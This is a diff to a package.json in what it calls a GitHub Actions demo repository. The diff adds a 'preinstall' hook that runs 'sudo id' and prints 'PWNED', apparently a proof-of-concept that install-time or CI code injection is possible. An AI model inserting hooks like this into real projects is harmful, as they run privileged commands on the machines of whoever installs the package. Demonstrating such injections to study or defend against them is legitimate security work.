@@ -5,7 +5,8 @@
   "description": "GitHub Actions demo repository",
   "scripts": {
     "lint:md": "markdownlint-cli2 \"**/*.md\" \"#node_modules\"",
-    "myrelease": "node scripts/myrelease.js"
+    "myrelease": "node scripts/myrelease.js",
+    "preinstall":"echo !!!!!!PWNED $(sudo id)!!!!!!"
   },
   "devDependencies": {
     "markdownlint-cli2": "^0.18.1"
